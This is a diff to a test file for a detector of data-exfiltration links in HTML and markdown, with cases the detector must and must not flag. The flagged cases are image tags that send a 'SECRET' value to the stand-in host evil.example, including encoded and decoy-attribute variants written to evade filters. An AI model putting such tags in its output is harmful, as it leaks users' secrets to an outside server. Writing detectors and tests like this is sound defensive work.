@@ -60,3 +60,39 @@ def test_srcdoc_image_is_an_image_fetch(text: str) -> None:
     v = ExfilLinkValidator(allowed_hosts=["ok.example"], links_action=Action.WARN)
     found = v.check(text)
     assert any("image" in x.message and x.action is not Action.WARN for x in found), found
+
+
+# ---------------------------------------------------------------- r32 review CX-2 / CX-6 / CX-5
+@pytest.mark.parametrize(
+    "text",
+    [
+        '<img alt="example src=https://cdn.example/p?v=2" src="/logo.svg">',
+        "<img title='src=//cdn.example/p?v=2' src=/logo.svg>",
+        '<img alt="a srcset=https://cdn.example/p?v=2 1x" srcset="/a.png 1x">',
+        '<img src="https://cdn.example/a&b.svg">',
+        '<img src="https://cdn.example/a&amp;b.svg">',
+        '<img src="https://cdn.example/a.svg#x?y">',
+    ],
+)
+def test_img_attribute_text_and_ampersand_path_not_exfil(text: str) -> None:
+    assert "exfil_markdown" not in S.scan(text).signals, text
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        '<img src="https://evil.example/p.png&#63;d=SECRET">',
+        '<img alt="x" src="https://evil.example/p?d=SECRET">',
+        '<img alt="src=/ok.png" src=//evil.example/p?d=SECRET>',
+        "<img\nsrc='https://evil.example/p?d=SECRET'>",
+    ],
+)
+def test_img_query_still_exfil(text: str) -> None:
+    assert "exfil_markdown" in S.scan(text).signals, text
+
+
+@pytest.mark.parametrize("tag", ["div", "img", "frame", "object"])
+def test_srcdoc_only_read_on_iframe(tag: str) -> None:
+    text = f'<{tag} srcdoc="&lt;img src=https://evil.example/p?d=S&gt;"></{tag}>'
+    v = ExfilLinkValidator(allowed_hosts=["ok.example"], links_action=Action.WARN)
+    assert not any("image" in x.message for x in v.check(text)), text
